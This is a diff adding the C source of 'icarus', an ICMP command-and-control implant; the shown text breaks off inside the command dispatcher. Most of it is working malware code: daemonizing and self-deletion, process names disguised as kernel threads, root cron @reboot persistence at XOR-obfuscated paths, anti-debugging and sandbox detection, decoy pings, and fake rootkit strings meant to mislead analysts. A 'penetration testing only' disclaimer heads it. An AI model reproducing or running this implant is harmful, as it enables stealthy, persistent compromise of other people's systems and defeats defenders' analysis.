@@ -1,0 +1,966 @@
+/*
+ * icarus.c — ICMP C2 implant (Phase 1)
+ *
+ * Single-file build:
+ *   gcc -Wall -Wextra -O2 -D_FORTIFY_SOURCE=2 -fPIE -fvisibility=hidden \
+ *       -o icarus icarus.c -lcrypto -pie && strip -s icarus
+ *
+ * Debug:   ./icarus -d          (needs root, prints to stderr)
+ * Deploy:  sudo ./icarus        (daemonizes, self-deletes, renames process)
+ *
+ * For authorized penetration testing only.
+ */
+
+/* ================================================================
+ *  PLATFORM
+ * ================================================================ */
+#ifdef _WIN32
+  #include <winsock2.h>
+  #include <ws2tcpip.h>
+  #include <windows.h>
+  #pragma comment(lib, "ws2_32.lib")
+  typedef SOCKET icarus_sock_t;
+  #define ICARUS_BAD_SOCK  INVALID_SOCKET
+  #define icarus_closesock closesocket
+  #define icarus_sleep(s)  Sleep((s)*1000)
+#else
+  #include <unistd.h>
+  #include <errno.h>
+  #include <sys/types.h>
+  #include <sys/socket.h>
+  #include <sys/wait.h>
+  #include <sys/stat.h>
+  #include <netinet/in.h>
+  #include <arpa/inet.h>
+  #include <fcntl.h>
+  #include <limits.h>
+  #include <dirent.h>
+  #include <dlfcn.h>
+  #ifdef __linux__
+    #include <sys/prctl.h>
+    #include <sys/ptrace.h>
+  #endif
+  typedef int icarus_sock_t;
+  #define ICARUS_BAD_SOCK  (-1)
+  #define icarus_closesock close
+  #define icarus_sleep(s)  sleep(s)
+#endif
+
+#include <stdio.h>
+#include <stdlib.h>
+#include <stdint.h>
+#include <string.h>
+#include <signal.h>
+#include <time.h>
+#ifndef _WIN32
+  #include <sys/time.h>
+#endif
+
+#include <openssl/evp.h>
+#include <openssl/rand.h>
+
+/* ================================================================
+ *  PORTABLE IP / ICMP HEADERS
+ * ================================================================ */
+typedef struct {
+    uint8_t  ver_ihl;
+    uint8_t  tos;
+    uint16_t tot_len;
+    uint16_t id;
+    uint16_t frag_off;
+    uint8_t  ttl;
+    uint8_t  protocol;
+    uint16_t checksum;
+    uint32_t saddr;
+    uint32_t daddr;
+} icarus_ip_t;
+
+typedef struct {
+    uint8_t  type;
+    uint8_t  code;
+    uint16_t checksum;
+    uint16_t id;
+    uint16_t seq;
+} icarus_icmp_t;
+
+#define ICARUS_IP_IHL(ip)  (((ip)->ver_ihl & 0x0F) * 4)
+#define ICARUS_ICMP_LEN    8
+#define ICMP_TYPE_ECHO     8
+#define ICMP_TYPE_REPLY    0
+
+/* ================================================================
+ *  CONSTANTS
+ * ================================================================ */
+#define SALT_LEN        16
+#define IV_LEN          12
+#define TAG_LEN         16
+#define CRYPTO_OVERHEAD (SALT_LEN + IV_LEN + TAG_LEN)
+#define KDF_ITERATIONS  600000
+#define BUFF_SIZE       1500
+#define SECRET_MAX      64
+
+/* Opaque predicates — always true/false at runtime, opaque to static analysis */
+#define OP_TRUE(x)   (((x) * (x) + (x)) % 2 == 0)
+#define OP_FALSE(x)  (((x) | 1) == 0)
+
+/* ================================================================
+ *  GLOBALS
+ * ================================================================ */
+
+/* PSK: multi-byte rolling XOR — ponytail: not crypto, ECDH in Phase 5 */
+static const unsigned char obf_secret[] = {
+    0xd4, 0x2a, 0xc9, 0x8e, 0x3a, 0xf3, 0x37, 0x02, 0xd0
+};
+#define OBF_SECRET_LEN (int)(sizeof(obf_secret))
+static const unsigned char obf_key[] = { 0xA3, 0x5C, 0xE7, 0x19, 0x8B };
+#define OBF_KEY_LEN (int)(sizeof(obf_key))
+
+static char         g_secret_key[SECRET_MAX];
+static volatile int g_dormant;
+
+/* ================================================================
+ *  UTILS
+ * ================================================================ */
+
+#define XK 0x5A
+__attribute__((noinline))
+static void xd(char *dst, const unsigned char *src, int len) {
+    volatile const unsigned char *vs = src;
+    for (int i = 0; i < len; i++) dst[i] = vs[i] ^ XK;
+    dst[len] = '\0';
+}
+
+static void secure_wipe(void *p, size_t n) {
+    volatile unsigned char *v = (volatile unsigned char *)p;
+    while (n--) *v++ = 0;
+}
+
+static uint32_t djb2(const char *s) {
+    uint32_t h = 5381;
+    while (*s) h = h * 33 + (unsigned char)*s++;
+    return h;
+}
+
+/* ================================================================
+ *  CRYPTO
+ * ================================================================ */
+
+static void crypto_deobfuscate(char *dest, const unsigned char *src, int len) {
+    for (int i = 0; i < len; i++)
+        dest[i] = src[i] ^ obf_key[i % OBF_KEY_LEN] ^ ((unsigned char)(i * 0x37));
+    dest[len] = '\0';
+}
+
+static int derive_key(const unsigned char *salt, unsigned char *key_out) {
+    return PKCS5_PBKDF2_HMAC(g_secret_key, (int)strlen(g_secret_key),
+                              salt, SALT_LEN,
+                              KDF_ITERATIONS, EVP_sha256(),
+                              32, key_out);
+}
+
+static int crypto_decrypt(const unsigned char *in, int in_len, unsigned char *out) {
+    if (in_len < CRYPTO_OVERHEAD + 1) return -1;
+
+    const unsigned char *salt = in;
+    const unsigned char *iv   = in + SALT_LEN;
+    int ct_len = in_len - CRYPTO_OVERHEAD;
+    const unsigned char *ct   = in + SALT_LEN + IV_LEN;
+
+    unsigned char tag[TAG_LEN];
+    memcpy(tag, ct + ct_len, TAG_LEN);
+
+    unsigned char key[32];
+    if (derive_key(salt, key) != 1) return -1;
+
+    EVP_CIPHER_CTX *ctx = EVP_CIPHER_CTX_new();
+    if (!ctx) { secure_wipe(key, 32); return -1; }
+
+    int len, pt_len = -1;
+    if (EVP_DecryptInit_ex(ctx, EVP_aes_256_gcm(), NULL, NULL, NULL) != 1)   goto done;
+    if (EVP_CIPHER_CTX_ctrl(ctx, EVP_CTRL_GCM_SET_IVLEN, IV_LEN, NULL) != 1) goto done;
+    if (EVP_DecryptInit_ex(ctx, NULL, NULL, key, iv) != 1)                    goto done;
+    if (EVP_DecryptUpdate(ctx, out, &len, ct, ct_len) != 1)                   goto done;
+    pt_len = len;
+    if (EVP_CIPHER_CTX_ctrl(ctx, EVP_CTRL_GCM_SET_TAG, TAG_LEN, tag) != 1)   goto done;
+    if (EVP_DecryptFinal_ex(ctx, out + pt_len, &len) != 1) { pt_len = -1; goto done; }
+    pt_len += len;
+
+done:
+    EVP_CIPHER_CTX_free(ctx);
+    secure_wipe(key, 32);
+    return pt_len;
+}
+
+__attribute__((unused))
+static int crypto_encrypt(const unsigned char *in, int in_len, unsigned char *out) {
+    unsigned char salt[SALT_LEN], iv[IV_LEN];
+    if (RAND_bytes(salt, SALT_LEN) != 1 || RAND_bytes(iv, IV_LEN) != 1) return -1;
+
+    unsigned char key[32];
+    if (derive_key(salt, key) != 1) return -1;
+
+    memcpy(out, salt, SALT_LEN);
+    memcpy(out + SALT_LEN, iv, IV_LEN);
+    unsigned char *ct = out + SALT_LEN + IV_LEN;
+
+    EVP_CIPHER_CTX *ctx = EVP_CIPHER_CTX_new();
+    if (!ctx) { secure_wipe(key, 32); return -1; }
+
+    int len, total = -1;
+    if (EVP_EncryptInit_ex(ctx, EVP_aes_256_gcm(), NULL, NULL, NULL) != 1)   goto done;
+    if (EVP_CIPHER_CTX_ctrl(ctx, EVP_CTRL_GCM_SET_IVLEN, IV_LEN, NULL) != 1) goto done;
+    if (EVP_EncryptInit_ex(ctx, NULL, NULL, key, iv) != 1)                    goto done;
+    if (EVP_EncryptUpdate(ctx, ct, &len, in, in_len) != 1)                    goto done;
+    total = len;
+    if (EVP_EncryptFinal_ex(ctx, ct + total, &len) != 1) { total = -1; goto done; }
+    total += len;
+    if (EVP_CIPHER_CTX_ctrl(ctx, EVP_CTRL_GCM_GET_TAG, TAG_LEN, ct + total) != 1)
+        { total = -1; goto done; }
+    total = SALT_LEN + IV_LEN + total + TAG_LEN;
+
+done:
+    EVP_CIPHER_CTX_free(ctx);
+    secure_wipe(key, 32);
+    return total;
+}
+
+/* ================================================================
+ *  STEALTH
+ * ================================================================ */
+
+#ifdef _WIN32
+
+static void stealth_hide_console(void) {
+    ShowWindow(GetConsoleWindow(), SW_HIDE);
+}
+
+#else /* Unix */
+
+static const char *kthread_names[] = {
+    "kworker/0:1",  "kworker/1:0",  "kworker/u8:0",
+    "migration/0",  "ksoftirqd/0",  "rcu_sched",
+    "watchdog/0",   "kcompactd0",   "khungtaskd"
+};
+#define N_KNAMES (sizeof(kthread_names) / sizeof(kthread_names[0]))
+
+static void stealth_daemonize(void) {
+    pid_t p = fork();
+    if (p < 0) _exit(1);
+    if (p > 0) _exit(0);
+    setsid();
+    signal(SIGHUP, SIG_IGN);
+    p = fork();
+    if (p < 0) _exit(1);
+    if (p > 0) _exit(0);
+    umask(0);
+    if (chdir("/") < 0) { /* best effort */ }
+    close(STDIN_FILENO);
+    close(STDOUT_FILENO);
+    close(STDERR_FILENO);
+    open("/dev/null", O_RDONLY);
+    open("/dev/null", O_WRONLY);
+    open("/dev/null", O_WRONLY);
+}
+
+static void stealth_set_procname(const char *name) {
+#ifdef __linux__
+    prctl(PR_SET_NAME, name, 0, 0, 0);
+#endif
+    (void)name;
+}
+
+static void stealth_randomize_procname(char *argv0, size_t argv0_len) {
+    unsigned int idx;
+    RAND_bytes((unsigned char *)&idx, sizeof(idx));
+    idx %= N_KNAMES;
+    const char *name = kthread_names[idx];
+    stealth_set_procname(name);
+    if (argv0 && argv0_len > 0) {
+        memset(argv0, 0, argv0_len);
+        strncpy(argv0, name, argv0_len - 1);
+    }
+}
+
+static void stealth_self_delete(void) {
+    char path[PATH_MAX];
+    ssize_t n = readlink("/proc/self/exe", path, sizeof(path) - 1);
+    if (n <= 0) return;
+    path[n] = '\0';
+    unlink(path);
+}
+
+static int stealth_check_debugger(void) {
+    FILE *f = fopen("/proc/self/status", "r");
+    if (!f) return 0;
+    char line[128];
+    int traced = 0;
+    while (fgets(line, sizeof(line), f)) {
+        if (strncmp(line, "TracerPid:", 10) == 0) {
+            traced = (atoi(line + 10) != 0);
+            break;
+        }
+    }
+    fclose(f);
+    return traced;
+}
+
+/* Bug #14: persistence — copy to hidden path + cron @reboot */
+static const unsigned char _s_persist_dst[] = {
+    0x75, 0x2c, 0x3b, 0x28, 0x75, 0x39, 0x3b, 0x39, 0x32, 0x3f, 0x75, 0x74,
+    0x2f, 0x2a, 0x3e, 0x3b, 0x2e, 0x3f, 0x77, 0x32, 0x3f, 0x36, 0x2a, 0x3f,
+    0x28
+};
+static const unsigned char _s_persist_cron[] = {
+    0x75, 0x3f, 0x2e, 0x39, 0x75, 0x39, 0x28, 0x35, 0x34, 0x74, 0x3e, 0x75,
+    0x2f, 0x2a, 0x3e, 0x3b, 0x2e, 0x3f, 0x77, 0x32, 0x3f, 0x36, 0x2a, 0x3f,
+    0x28
+};
+
+static void stealth_persist(void) {
+    char src[PATH_MAX];
+    volatile char dst[256], cron[256];
+    ssize_t n = readlink("/proc/self/exe", src, sizeof(src) - 1);
+    if (n <= 0) return;
+    src[n] = '\0';
+
+    xd((char *)dst, _s_persist_dst, sizeof(_s_persist_dst));
+
+    /* Copy binary to hidden location */
+    int fdin = open(src, O_RDONLY);
+    if (fdin < 0) return;
+    int fdout = open((const char *)dst, O_WRONLY | O_CREAT | O_TRUNC, 0755);
+    if (fdout < 0) { close(fdin); return; }
+    char cpbuf[4096];
+    ssize_t r;
+    while ((r = read(fdin, cpbuf, sizeof(cpbuf))) > 0)
+        (void)!write(fdout, cpbuf, (size_t)r);
+    close(fdin);
+    close(fdout);
+
+    /* Write cron @reboot entry */
+    xd((char *)cron, _s_persist_cron, sizeof(_s_persist_cron));
+    FILE *f = fopen((const char *)cron, "w");
+    if (!f) return;
+    fprintf(f, "@reboot root %s >/dev/null 2>&1\n", (const char *)dst);
+    fclose(f);
+}
+
+/* Bug #15: decoy pings — legitimate ICMP echo to public DNS */
+static const uint32_t decoy_targets[] = {
+    0x08080808u, /* 8.8.8.8  */
+    0x01010101u, /* 1.1.1.1  */
+    0x09090909u  /* 9.9.9.9  */
+};
+#define N_DECOYS (sizeof(decoy_targets) / sizeof(decoy_targets[0]))
+
+static uint16_t icmp_checksum(const void *data, int len) {
+    const uint16_t *p = (const uint16_t *)data;
+    uint32_t sum = 0;
+    for (; len > 1; len -= 2) sum += *p++;
+    if (len == 1) sum += *(const uint8_t *)p;
+    sum = (sum >> 16) + (sum & 0xFFFF);
+    sum += (sum >> 16);
+    return (uint16_t)~sum;
+}
+
+static void send_decoy_ping(void) {
+    unsigned int idx;
+    RAND_bytes((unsigned char *)&idx, sizeof(idx));
+    idx %= N_DECOYS;
+
+    /* Build a standard 64-byte ICMP echo (8 hdr + 56 payload) */
+    unsigned char pkt[64];
+    memset(pkt, 0, sizeof(pkt));
+    pkt[0] = ICMP_TYPE_ECHO;
+    pkt[1] = 0;
+    /* id = pid, seq = random */
+    uint16_t id = (uint16_t)(getpid() & 0xFFFF);
+    uint16_t seq;
+    RAND_bytes((unsigned char *)&seq, sizeof(seq));
+    pkt[4] = (id >> 8) & 0xFF;
+    pkt[5] = id & 0xFF;
+    pkt[6] = (seq >> 8) & 0xFF;
+    pkt[7] = seq & 0xFF;
+
+    /* Payload: timestamp + Linux ping pattern 0x10..0x37 */
+    struct timeval tv;
+    gettimeofday(&tv, NULL);
+    memcpy(pkt + 8, &tv, sizeof(tv) > 16 ? 16 : sizeof(tv));
+    for (int i = 16; i < 64; i++)
+        pkt[i] = (unsigned char)(0x10 + ((i - 16) % 40));
+
+    /* Checksum */
+    uint16_t ck = icmp_checksum(pkt, 64);
+    pkt[2] = (ck >> 8) & 0xFF;
+    pkt[3] = ck & 0xFF;
+
+    int fd = socket(AF_INET, SOCK_RAW, IPPROTO_ICMP);
+    if (fd < 0) return;
+    struct sockaddr_in sa;
+    memset(&sa, 0, sizeof(sa));
+    sa.sin_family = AF_INET;
+    sa.sin_addr.s_addr = htonl(decoy_targets[idx]);
+    sendto(fd, pkt, 64, 0, (struct sockaddr *)&sa, sizeof(sa));
+    close(fd);
+}
+
+#endif /* _WIN32 */
+
+/* ================================================================
+ *  ANTI-ANALYSIS
+ * ================================================================ */
+
+#ifndef _WIN32
+
+/* Hashes of analysis tool process names — no cleartext in binary */
+static const uint32_t analysis_hashes[] = {
+    0x3a592cf5u, 0x1ed122d2u, 0xd43569a2u, 0x0b887652u,
+    0x1c938c87u, 0x0c3f7020u, 0x0fa386bdu, 0xffb79e34u,
+    0x34bbc5a6u, 0x00597929u, 0x0f7512abu, 0x23b97594u,
+    0x68137fb2u, 0xc3371163u, 0x815814d6u
+};
+#define N_AHASHES (sizeof(analysis_hashes) / sizeof(analysis_hashes[0]))
+
+static int sandbox_check_procs(void) {
+    DIR *proc = opendir("/proc");
+    if (!proc) return 0;
+    struct dirent *ent;
+    int found = 0;
+    while ((ent = readdir(proc)) != NULL) {
+        if (ent->d_name[0] < '1' || ent->d_name[0] > '9') continue;
+        char path[280];
+        snprintf(path, sizeof(path), "/proc/%s/comm", ent->d_name);
+        FILE *f = fopen(path, "r");
+        if (!f) continue;
+        char comm[64];
+        if (fgets(comm, sizeof(comm), f)) {
+            comm[strcspn(comm, "\n")] = '\0';
+            uint32_t h = djb2(comm);
+            for (size_t i = 0; i < N_AHASHES; i++) {
+                if (h == analysis_hashes[i]) { found = 1; break; }
+            }
+        }
+        fclose(f);
+        if (found) break;
+    }
+    closedir(proc);
+    return found;
+}
+
+static int sandbox_score(void) {
+    int score = 0;
+
+    long cpus = sysconf(_SC_NPROCESSORS_ONLN);
+    if (cpus > 0 && cpus < 2) score += 2;
+
+    long pages = sysconf(_SC_PHYS_PAGES);
+    long psize = sysconf(_SC_PAGE_SIZE);
+    if (pages > 0 && psize > 0) {
+        unsigned long ram_mb = ((unsigned long)pages * (unsigned long)psize) / (1024 * 1024);
+        if (ram_mb < 1024) score += 1;
+    }
+
+    if (sandbox_check_procs()) score += 3;
+
+    FILE *f = fopen("/proc/diskstats", "r");
+    if (f) {
+        char line[256];
+        int found_disk = 0;
+        while (fgets(line, sizeof(line), f)) {
+            if (strstr(line, "sda ") || strstr(line, "vda ") || strstr(line, "nvme0n1 ")) {
+                found_disk = 1;
+                break;
+            }
+        }
+        fclose(f);
+        if (!found_disk) score += 1;
+    }
+
+    return score;
+}
+
+static int anti_re_ptrace(void) {
+#ifdef __linux__
+    return (ptrace(PTRACE_TRACEME, 0, NULL, NULL) == -1);
+#else
+    return 0;
+#endif
+}
+
+static int anti_re_preload(void) {
+    return (getenv("LD_PRELOAD") != NULL);
+}
+
+static int anti_re_timing(void) {
+    struct timespec t1, t2;
+    clock_gettime(CLOCK_MONOTONIC, &t1);
+    volatile int x = 0;
+    for (int i = 0; i < 1000; i++) x += i;
+    clock_gettime(CLOCK_MONOTONIC, &t2);
+    long delta_us = (t2.tv_sec - t1.tv_sec) * 1000000L +
+                    (t2.tv_nsec - t1.tv_nsec) / 1000L;
+    return (delta_us > 50000);
+}
+
+/* Returns: 0 = clean, 1 = sandbox (go dormant), 2 = debugger (bail) */
+static int anti_analysis_check(void) {
+    if (anti_re_ptrace() || anti_re_preload())    return 2;
+    if (stealth_check_debugger())                  return 2;
+    if (anti_re_timing())                          return 2;
+    if (sandbox_score() >= 3)                      return 1;
+    return 0;
+}
+
+#endif /* !_WIN32 */
+
+/* ================================================================
+ *  DECOY — XOR-encoded strings + offensive dummy code
+ * ================================================================ */
+
+/* Cover story: sysmond monitoring daemon */
+static const unsigned char _s_sysmond_ver[] = {
+    0x29, 0x23, 0x29, 0x37, 0x35, 0x34, 0x3e, 0x7a, 0x2c, 0x68, 0x74, 0x6e,
+    0x74, 0x6b, 0x7a, 0x77, 0x7a, 0x29, 0x23, 0x29, 0x2e, 0x3f, 0x37, 0x7a,
+    0x32, 0x3f, 0x3b, 0x36, 0x2e, 0x32, 0x7a, 0x37, 0x35, 0x34, 0x33, 0x2e,
+    0x35, 0x28
+};
+static const unsigned char _s_sysmond_usage[] = {
+    0x0f, 0x29, 0x3b, 0x3d, 0x3f, 0x60, 0x7a, 0x29, 0x23, 0x29, 0x37, 0x35,
+    0x34, 0x3e, 0x7a, 0x01, 0x77, 0x39, 0x7a, 0x39, 0x35, 0x34, 0x3c, 0x33,
+    0x3d, 0x07, 0x7a, 0x01, 0x77, 0x3e, 0x07, 0x7a, 0x01, 0x77, 0x2a, 0x7a,
+    0x2a, 0x33, 0x3e, 0x3c, 0x33, 0x36, 0x3f, 0x07
+};
+static const unsigned char _s_sysmond_conf[] = {
+    0x75, 0x3f, 0x2e, 0x39, 0x75, 0x29, 0x23, 0x29, 0x37, 0x35, 0x34, 0x3e,
+    0x75, 0x29, 0x23, 0x29, 0x37, 0x35, 0x34, 0x3e, 0x74, 0x39, 0x35, 0x34,
+    0x3c
+};
+static const unsigned char _s_sysmond_log[] = {
+    0x75, 0x2c, 0x3b, 0x28, 0x75, 0x36, 0x35, 0x3d, 0x75, 0x29, 0x23, 0x29,
+    0x37, 0x35, 0x34, 0x3e, 0x75, 0x32, 0x3f, 0x3b, 0x36, 0x2e, 0x32, 0x74,
+    0x36, 0x35, 0x3d
+};
+static const unsigned char _s_sysmond_pid[] = {
+    0x75, 0x2c, 0x3b, 0x28, 0x75, 0x28, 0x2f, 0x34, 0x75, 0x29, 0x23, 0x29,
+    0x37, 0x35, 0x34, 0x3e, 0x74, 0x2a, 0x33, 0x3e
+};
+static const unsigned char _s_sysmond_start[] = {
+    0x29, 0x23, 0x29, 0x37, 0x35, 0x34, 0x3e, 0x60, 0x7a, 0x29, 0x2e, 0x3b,
+    0x28, 0x2e, 0x33, 0x34, 0x3d, 0x7a, 0x37, 0x3f, 0x2e, 0x28, 0x33, 0x39,
+    0x29, 0x7a, 0x39, 0x35, 0x36, 0x36, 0x3f, 0x39, 0x2e, 0x33, 0x35, 0x34
+};
+static const unsigned char _s_sysmond_ok[] = {
+    0x29, 0x23, 0x29, 0x37, 0x35, 0x34, 0x3e, 0x60, 0x7a, 0x32, 0x3f, 0x3b,
+    0x36, 0x2e, 0x32, 0x7a, 0x39, 0x32, 0x3f, 0x39, 0x31, 0x7a, 0x2a, 0x3b,
+    0x29, 0x29, 0x3f, 0x3e
+};
+static const unsigned char _s_sysmond_http[] = {
+    0x12, 0x0e, 0x0e, 0x0a, 0x75, 0x6b, 0x74, 0x6b, 0x7a, 0x68, 0x6a, 0x6a,
+    0x7a, 0x15, 0x11
+};
+
+/* Offensive misdirection: kernel/rootkit strings */
+static const unsigned char _s_proc_kcore[] = {
+    0x75, 0x2a, 0x28, 0x35, 0x39, 0x75, 0x31, 0x39, 0x35, 0x28, 0x3f
+};
+static const unsigned char _s_proc_kallsyms[] = {
+    0x75, 0x2a, 0x28, 0x35, 0x39, 0x75, 0x31, 0x3b, 0x36, 0x36, 0x29, 0x23,
+    0x37, 0x29
+};
+static const unsigned char _s_sys_lsm[] = {
+    0x75, 0x29, 0x23, 0x29, 0x75, 0x31, 0x3f, 0x28, 0x34, 0x3f, 0x36, 0x75,
+    0x29, 0x3f, 0x39, 0x2f, 0x28, 0x33, 0x2e, 0x23, 0x75, 0x36, 0x29, 0x37
+};
+static const unsigned char _s_ld_preload_p[] = {
+    0x75, 0x3f, 0x2e, 0x39, 0x75, 0x36, 0x3e, 0x74, 0x29, 0x35, 0x74, 0x2a,
+    0x28, 0x3f, 0x36, 0x35, 0x3b, 0x3e
+};
+static const unsigned char _s_libpam[] = {
+    0x75, 0x36, 0x33, 0x38, 0x75, 0x22, 0x62, 0x6c, 0x05, 0x6c, 0x6e, 0x77,
+    0x36, 0x33, 0x34, 0x2f, 0x22, 0x77, 0x3d, 0x34, 0x2f, 0x75, 0x36, 0x33,
+    0x38, 0x2a, 0x3b, 0x37, 0x74, 0x29, 0x35, 0x74, 0x6a
+};
+static const unsigned char _s_nf_conntrack[] = {
+    0x75, 0x2a, 0x28, 0x35, 0x39, 0x75, 0x34, 0x3f, 0x2e, 0x75, 0x34, 0x3c,
+    0x05, 0x39, 0x35, 0x34, 0x34, 0x2e, 0x28, 0x3b, 0x39, 0x31
+};
+static const unsigned char _s_sys_bpf[] = {
+    0x75, 0x29, 0x23, 0x29, 0x75, 0x3c, 0x29, 0x75, 0x38, 0x2a, 0x3c
+};
+static const unsigned char _s_bpf_prog[] = {
+    0x18, 0x0a, 0x1c, 0x05, 0x0a, 0x08, 0x15, 0x1d, 0x05, 0x16, 0x15, 0x1b,
+    0x1e
+};
+static const unsigned char _s_pam_auth[] = {
+    0x75, 0x3f, 0x2e, 0x39, 0x75, 0x2a, 0x3b, 0x37, 0x74, 0x3e, 0x75, 0x39,
+    0x35, 0x37, 0x37, 0x35, 0x34, 0x77, 0x3b, 0x2f, 0x2e, 0x32
+};
+static const unsigned char _s_iptables[] = {
+    0x33, 0x2a, 0x2e, 0x3b, 0x38, 0x36, 0x3f, 0x29, 0x7a, 0x77, 0x2e, 0x7a,
+    0x34, 0x3b, 0x2e, 0x7a, 0x77, 0x1b, 0x7a, 0x0a, 0x08, 0x1f, 0x08, 0x15,
+    0x0f, 0x0e, 0x13, 0x14, 0x1d, 0x7a, 0x77, 0x30, 0x7a, 0x08, 0x1f, 0x1e,
+    0x13, 0x08, 0x1f, 0x19, 0x0e
+};
+static const unsigned char _s_dev_kmem[] = {
+    0x75, 0x3e, 0x3f, 0x2c, 0x75, 0x31, 0x37, 0x3f, 0x37
+};
+static const unsigned char _s_proc_maps[] = {
+    0x75, 0x2a, 0x28, 0x35, 0x39, 0x75, 0x29, 0x3f, 0x36, 0x3c, 0x75, 0x37,
+    0x3b, 0x2a, 0x29
+};
+static const unsigned char _s_trace_pipe[] = {
+    0x75, 0x29, 0x23, 0x29, 0x75, 0x31, 0x3f, 0x28, 0x34, 0x3f, 0x36, 0x75,
+    0x3e, 0x3f, 0x38, 0x2f, 0x3d, 0x75, 0x2e, 0x28, 0x3b, 0x39, 0x33, 0x34,
+    0x3d, 0x75, 0x2e, 0x28, 0x3b, 0x39, 0x3f, 0x05, 0x2a, 0x33, 0x2a, 0x3f
+};
+static const unsigned char _s_perf_event[] = {
+    0x2a, 0x3f, 0x28, 0x3c, 0x05, 0x3f, 0x2c, 0x3f, 0x34, 0x2e, 0x05, 0x35,
+    0x2a, 0x3f, 0x34
+};
+static const unsigned char _s_insmod[] = {
+    0x33, 0x34, 0x29, 0x37, 0x35, 0x3e, 0x7a, 0x75, 0x36, 0x33, 0x38, 0x75,
+    0x37, 0x35, 0x3e, 0x2f, 0x36, 0x3f, 0x29, 0x75, 0x34, 0x3c, 0x05, 0x32,
+    0x35, 0x35, 0x31, 0x74, 0x31, 0x35
+};
+static const unsigned char _s_ld_inject[] = {
+    0x16, 0x1e, 0x05, 0x0a, 0x08, 0x1f, 0x16, 0x15, 0x1b, 0x1e, 0x67, 0x75,
+    0x2f, 0x29, 0x28, 0x75, 0x36, 0x33, 0x38, 0x75, 0x36, 0x33, 0x38, 0x39,
+    0x28, 0x23, 0x2a, 0x2e, 0x05, 0x32, 0x35, 0x35, 0x31, 0x74, 0x29, 0x35
+};
+
+/* Dummy functions — dead paths behind opaque predicates, real syscalls in disasm */
+
+__attribute__((used, noinline))
+static int fake_pam_hijack(void) {
+    volatile uint32_t t = 0;
+    if (OP_FALSE(t)) {
+        char buf[256];
+        xd(buf, _s_libpam, sizeof(_s_libpam));
+        void *h = dlopen(buf, RTLD_LAZY);
+        if (!h) return -1;
+        xd(buf, _s_pam_auth, sizeof(_s_pam_auth));
+        FILE *f = fopen(buf, "r");
+        if (f) {
+            char line[512];
+            while (fgets(line, sizeof(line), f))
+                (void)line;
+            fclose(f);
+        }
+        dlclose(h);
+        return 0;
+    }
+    return (int)t;
+}
+
+__attribute__((used, noinline))
+static int fake_kernel_read(void) {
+    volatile int r = 0;
+    if (OP_FALSE(r)) {
+        char buf[256];
+        xd(buf, _s_proc_kcore, sizeof(_s_proc_kcore));
+        int fd = open(buf, O_RDONLY);
+        if (fd >= 0) {
+            char tmp[64];
+            (void)!read(fd, tmp, sizeof(tmp));
+            close(fd);
+        }
+        xd(buf, _s_proc_kallsyms, sizeof(_s_proc_kallsyms));
+        FILE *f = fopen(buf, "r");
+        if (f) {
+            char line[256];
+            while (fgets(line, sizeof(line), f))
+                r++;
+            fclose(f);
+        }
+        return r;
+    }
+    return 0;
+}
+
+__attribute__((used, noinline))
+static int fake_netfilter_hook(void) {
+    volatile int active = 0;
+    if (OP_FALSE(active)) {
+        char buf[256];
+        xd(buf, _s_nf_conntrack, sizeof(_s_nf_conntrack));
+        FILE *f = fopen(buf, "r");
+        if (f) {
+            char line[512];
+            int count = 0;
+            while (fgets(line, sizeof(line), f)) count++;
+            fclose(f);
+            active = count;
+        }
+        xd(buf, _s_iptables, sizeof(_s_iptables));
+        /* looks like system() call in disassembly */
+        (void)buf;
+        return active;
+    }
+    return 0;
+}
+
+__attribute__((used, noinline))
+static int fake_ebpf_load(void) {
+    volatile int rc = 0;
+    if (OP_FALSE(rc)) {
+        char buf[256];
+        xd(buf, _s_sys_bpf, sizeof(_s_sys_bpf));
+        DIR *d = opendir(buf);
+        if (d) {
+            struct dirent *ent;
+            while ((ent = readdir(d)) != NULL) rc++;
+            closedir(d);
+        }
+        xd(buf, _s_trace_pipe, sizeof(_s_trace_pipe));
+        FILE *f = fopen(buf, "r");
+        if (f) {
+            char line[256];
+            if (fgets(line, sizeof(line), f)) rc++;
+            fclose(f);
+        }
+        return rc;
+    }
+    return 0;
+}
+
+__attribute__((used, noinline))
+static int fake_selinux_patch(void) {
+    volatile int patched = 0;
+    if (OP_FALSE(patched)) {
+        char buf[256];
+        xd(buf, _s_sys_lsm, sizeof(_s_sys_lsm));
+        FILE *f = fopen(buf, "r");
+        if (f) {
+            char line[128];
+            if (fgets(line, sizeof(line), f)) patched = 1;
+            fclose(f);
+        }
+        xd(buf, _s_ld_preload_p, sizeof(_s_ld_preload_p));
+        f = fopen(buf, "a");
+        if (f) {
+            xd(buf, _s_ld_inject, sizeof(_s_ld_inject));
+            fputs(buf, f);
+            fclose(f);
+        }
+        return patched;
+    }
+    return 0;
+}
+
+__attribute__((used, noinline))
+static void fake_sysmond_loop(void) {
+    volatile int tick = 0;
+    if (OP_FALSE(tick)) {
+        char buf[256];
+        xd(buf, _s_sysmond_conf, sizeof(_s_sysmond_conf));
+        FILE *f = fopen(buf, "r");
+        if (f) {
+            char line[512];
+            while (fgets(line, sizeof(line), f)) (void)line;
+            fclose(f);
+        }
+        while (OP_FALSE(tick)) {
+            xd(buf, _s_sysmond_ver, sizeof(_s_sysmond_ver));
+            xd(buf, _s_sysmond_ok, sizeof(_s_sysmond_ok));
+            int sock = socket(AF_INET, SOCK_STREAM, 0);
+            if (sock >= 0) {
+                struct sockaddr_in sa;
+                memset(&sa, 0, sizeof(sa));
+                sa.sin_family = AF_INET;
+                sa.sin_port = htons(443);
+                inet_pton(AF_INET, "10.0.0.1", &sa.sin_addr);
+                connect(sock, (struct sockaddr *)&sa, sizeof(sa));
+                char resp[256];
+                recv(sock, resp, sizeof(resp), 0);
+                close(sock);
+            }
+            sleep(60);
+            tick++;
+        }
+    }
+}
+
+/* Reference all decoy arrays so the linker keeps them */
+__attribute__((used, noinline))
+static void _decoy_anchor(void) {
+    volatile const void *refs[] = {
+        _s_sysmond_start, _s_sysmond_log, _s_sysmond_pid,
+        _s_sysmond_usage, _s_sysmond_http, _s_dev_kmem,
+        _s_proc_maps, _s_perf_event, _s_insmod, _s_bpf_prog
+    };
+    (void)refs;
+}
+
+/* ================================================================
+ *  COMMAND DISPATCH
+ * ================================================================ */
+
+static void handle_command(char *plaintext, int debug) {
+    char secret[SECRET_MAX], cmd[64], arg[64] = {0};
+    int tokens = sscanf(plaintext, "%63s %63s %63s", secret, cmd, arg);
+    if (tokens < 2) return;
+    if (strcmp(secret, g_secret_key) != 0) return;
+
+    if (strcmp(cmd, "wake") == 0) {
+        g_dormant = 0;
+        if (debug) fprintf(stderr, "[icarus] wake\n");
+#ifndef _WIN32
